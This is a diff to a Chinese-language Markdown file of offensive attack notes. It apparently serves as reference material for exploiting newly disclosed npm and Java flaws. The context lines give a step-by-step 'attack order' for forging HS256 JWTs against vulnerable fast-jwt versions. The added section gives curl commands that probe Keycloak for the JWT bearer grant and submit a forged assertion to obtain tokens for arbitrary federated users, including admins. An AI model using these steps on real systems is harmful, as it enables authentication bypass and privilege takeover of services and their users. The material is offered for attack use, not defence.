@@ -103,3 +103,26 @@ console.log(verifier(h + '.' + p + '.' + sig));   // { admin: true, sub: 'attack
 打站顺序：先指纹 `fast-jwt 6.2.0–6.2.4`（`package.json` / error stack / `@fastify/jwt` 版本）→ 拿目标公钥（JWKS 或 `/public.pem`）→ 挑一个非空白前导字节自签 HS256 → 打需要身份的接口。如果目标 key 是干净 PEM（无前缀），这条路不通，转 kid/jku 注入。
 
 同批 2026-11 npm 高危实测台账见 `ghsa-skill-builder/references/ghsa-2026-11-npm-critical.md`。
+
+## Keycloak JWT 算法混淆绕过（CVE-2026-11800，2026-11，修 26.6.4）
+
+`keycloak-services` ≤26.6.3 的 **JWT Authorization Grant** flow 有算法混淆：攻击者持**合法 client credentials**，
+构造一个 `typ=JWT` 且 `alg` 与签名算法不匹配的 assertion，服务端仍按声明的 alg 验签 → **签名验证被绕**。
+拿到 assertion 后可申请任意 **federated user** 的 scoped token（含 admin 角色的用户）。
+
+**前提**：目标启用了 JWT Authorization Grant（非默认，但 federation 场景常见），且攻击者有一个有效的 client_id/secret。
+
+```bash
+# 1) 探是否启用
+curl -s https://kc/realms/<realm>/.well-known/openid-configuration | grep -o 'grant_types_supported.*'
+# 看有没有 urn:ietf:params:oauth:grant-type:jwt-bearer
+
+# 2) 用合法 client 换 token，assertion 用 HS256 配上公钥当 key 的经典混淆
+curl -s -X POST https://kc/realms/<realm>/protocol/openid-connect/token \
+  -d grant_type=urn:ietf:params:oauth:grant-type:jwt-bearer \
+  -d client_id=<合法client> -d client_secret=<合法secret> \
+  -d assertion=<伪造JWT>
+```
+
+同批还有 5 条 keycloak-services（UMA 权限范围越权、URI 路径授权绕过、禁用客户端重新启用接管、大小写不敏感 XSS、任意信息泄露），
+详见 `infra-daemon-vuln-matrix/references/java-ruby-2026-11-osv-critical.md`。
